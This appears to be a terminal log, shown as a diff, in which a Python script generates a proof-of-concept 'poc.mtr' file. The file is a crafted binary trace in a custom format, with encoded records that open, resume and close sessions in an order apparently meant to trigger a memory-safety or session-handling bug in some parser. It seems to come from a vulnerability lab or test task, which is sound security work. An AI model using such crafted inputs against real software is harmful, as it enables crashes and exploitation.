@@ -1,0 +1,75 @@
+New Terminal Output:
+
+root@1b652b4ee11f:/app# cat << 'EOF' > /tmp/gen_poc.py
+> import struct
+> import binascii
+> from pathlib import Path
+>
+> MAGIC = b"MTRACE1\x00"
+> HEADER_SIZE = 24
+>
+> def record(record_type, session_id, payload, sequence, key):
+>     encoded_session = session_id ^ ((key + sequence * 19) & 0xFFFF)
+>     encoded_payload = bytes(
+>         value ^ ((key + record_type + sequence * 11 + index * 7) & 0xFF)
+>         for index, value in enumerate(payload)
+>     )
+>     checksum_input = struct.pack(
+>         ">BBHH", record_type, 0, sequence, session_id
+>     ) + payload
+>     checksum = binascii.crc32(checksum_input)
+>     return (
+>         struct.pack(
+>             ">HBBHH",
+>             len(payload),
+>             record_type,
+>             0,
+>             sequence,
+>             encoded_session,
+>         )
+>         + encoded_payload
+>         + struct.pack(">I", checksum)
+>     )
+>
+> def build(records, key):
+>     encoded_records = b"".join(
+>         record(*item, sequence, key)
+>         for sequence, item in enumerate(records)
+>     )
+>     header = struct.pack(
+>         ">8sHHHHIHH",
+>         MAGIC,
+>         1,
+>         0,
+>         4, # session slot count (let's make it 4)
+>         len(records),
+>         HEADER_SIZE,
+>         key,
+>         0,
+>     )
+>     body = header + encoded_records
+>     return body + struct.pack(">I", binascii.crc32(body))
+>
+> # Sequence of records:
+> # 0: OPEN session 0, context size 16
+> # 1: CHECKPOINT session 0, token 0
+> # 2: RESUME session 1, token 0
+> # 3: CLOSE session 0
+> # 4: CLOSE session 1
+> # 5: END session 0
+>
+> poc = build([
+>     (0x10, 0, struct.pack(">H", 16)),
+>     (0x20, 0, struct.pack(">H", 0)),
+>     (0x30, 1, struct.pack(">H", 0)),
+>     (0x40, 0, b""),
+>     (0x40, 1, b""),
+>     (0xFF, 0, b""),
+> ], key=0x4D21)
+>
+> Path("/tmp/poc.mtr").write_bytes(poc)
+> print("Generated poc.mtr")
+> EOF
+root@1b652b4ee11f:/app# python3 /tmp/gen_poc.py
+Generated poc.mtr
+root@1b652b4ee11f:/app#
